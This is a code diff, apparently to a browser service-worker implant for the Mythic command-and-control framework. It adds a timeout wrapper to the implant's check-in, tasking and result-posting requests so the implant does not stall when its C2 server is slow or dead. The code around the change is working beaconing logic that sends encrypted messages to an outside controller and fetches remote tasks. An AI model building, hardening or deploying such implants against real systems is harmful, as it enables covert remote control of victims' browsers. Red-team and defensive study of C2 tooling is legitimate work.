@@ -162,9 +162,27 @@ async function decryptMessage(b64) {
 // ---------------------------------------------------------------------------
 // Send / receive
 // ---------------------------------------------------------------------------
+// fetch() with a hard timeout. The SW must never hang on a dead/slow C2: during
+// the GAP phase-1 open the browser would sit "loading" for the full network
+// timeout otherwise. On timeout the caller sees the same shape as a network
+// error (resp.ok === false).
+async function fetchWithTimeout(url, opts = {}, ms = 15000) {
+  const ctrl = new AbortController();
+  const timer = setTimeout(() => ctrl.abort(), ms);
+  try {
+    return await fetch(url, { ...opts, signal: ctrl.signal });
+  } catch (e) {
+    // AbortError -> return a minimal response-like object so callers can check
+    // .ok / .status without a second try/catch.
+    return { ok: false, status: 0, text: async () => "" };
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
 async function postMessage(obj) {
   const enc = await encryptMessage(CALLBACK_UUID, obj);
-  const resp = await fetch(POST_URL, { method: "POST", body: enc });
+  const resp = await fetchWithTimeout(POST_URL, { method: "POST", body: enc });
   const respText = await resp.text();
   if (!respText) return null;
   try {
@@ -181,7 +199,7 @@ async function getTasking() {
     tasking_size: -1,
   });
   const url = GET_URL + "?" + QUERY_PARAM + "=" + base64ToBase64Url(enc);
-  const resp = await fetch(url, { method: "GET" });
+  const resp = await fetchWithTimeout(url, { method: "GET" });
   const respText = await resp.text();
   if (!respText) return { action: "get_tasking", tasks: [] };
   try {
@@ -211,7 +229,7 @@ async function checkin() {
     domain: "",
   };
   const enc = await encryptMessage(MYTHIC_UUID, msg);
-  const resp = await fetch(POST_URL, { method: "POST", body: enc });
+  const resp = await fetchWithTimeout(POST_URL, { method: "POST", body: enc });
   const respText = await resp.text();
   console.log("checkin HTTP status:", resp.status, "len:", respText.length);
   if (!resp.ok) {
